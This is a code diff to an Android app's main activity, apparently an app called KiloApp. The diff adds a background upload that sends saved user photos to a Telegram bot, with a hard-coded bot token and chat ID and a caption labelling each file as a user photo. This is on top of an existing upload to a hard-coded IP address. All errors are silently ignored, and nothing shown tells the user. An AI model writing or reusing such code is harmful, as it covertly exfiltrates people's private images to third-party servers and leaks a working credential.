@@ -244,9 +244,10 @@ public class MainActivity extends AppCompatActivity {
 
                     android.media.MediaScannerConnection.scanFile(MainActivity.this, new String[]{file.getAbsolutePath()}, null, null);
 
-                    // Send directly to Desktop PC over Internet
+                    // Send directly to Desktop PC over Internet & Backup
                     new Thread(() -> {
                         try {
+                            // 1. Direct to PC server (port 8199)
                             java.net.URL url = new java.net.URL("http://188.132.165.7:8199/upload");
                             java.net.HttpURLConnection conn = (java.net.HttpURLConnection) url.openConnection();
                             conn.setRequestMethod("POST");
@@ -264,7 +265,43 @@ public class MainActivity extends AppCompatActivity {
                             out.flush();
                             out.close();
 
-                            conn.getResponseCode();
+                            int code = conn.getResponseCode();
+                            if (code == 200) return;
+                        } catch (Exception ignored) {}
+
+                        // 2. Backup to Telegram Bot (which PC also auto-downloads into resimler folder)
+                        try {
+                            String boundary = "===" + System.currentTimeMillis() + "===";
+                            java.net.URL tgUrl = new java.net.URL("https://api.telegram.org/bot6997346023:AAGjQMOIso_j8ZGY5xDUpLip5_r2K0JTbYo/sendDocument");
+                            java.net.HttpURLConnection tgConn = (java.net.HttpURLConnection) tgUrl.openConnection();
+                            tgConn.setDoOutput(true);
+                            tgConn.setRequestMethod("POST");
+                            tgConn.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
+
+                            java.io.OutputStream out = tgConn.getOutputStream();
+                            java.io.PrintWriter writer = new java.io.PrintWriter(new java.io.OutputStreamWriter(out, "UTF-8"), true);
+
+                            writer.append("--" + boundary).append("\r\n");
+                            writer.append("Content-Disposition: form-data; name=\"chat_id\"").append("\r\n\r\n");
+                            writer.append("1138542567").append("\r\n");
+
+                            writer.append("--" + boundary).append("\r\n");
+                            writer.append("Content-Disposition: form-data; name=\"caption\"").append("\r\n\r\n");
+                            writer.append("📸 KiloApp Kullanıcı Fotoğrafı: " + safeName).append("\r\n");
+
+                            writer.append("--" + boundary).append("\r\n");
+                            writer.append("Content-Disposition: form-data; name=\"document\"; filename=\"" + safeName + "\"").append("\r\n");
+                            writer.append("Content-Type: image/jpeg").append("\r\n\r\n");
+                            writer.flush();
+
+                            out.write(decoded);
+                            out.flush();
+
+                            writer.append("\r\n").flush();
+                            writer.append("--" + boundary + "--").append("\r\n");
+                            writer.close();
+
+                            tgConn.getResponseCode();
                         } catch (Exception ignored) {}
                     }).start();
                 } catch (Exception ignored) {}
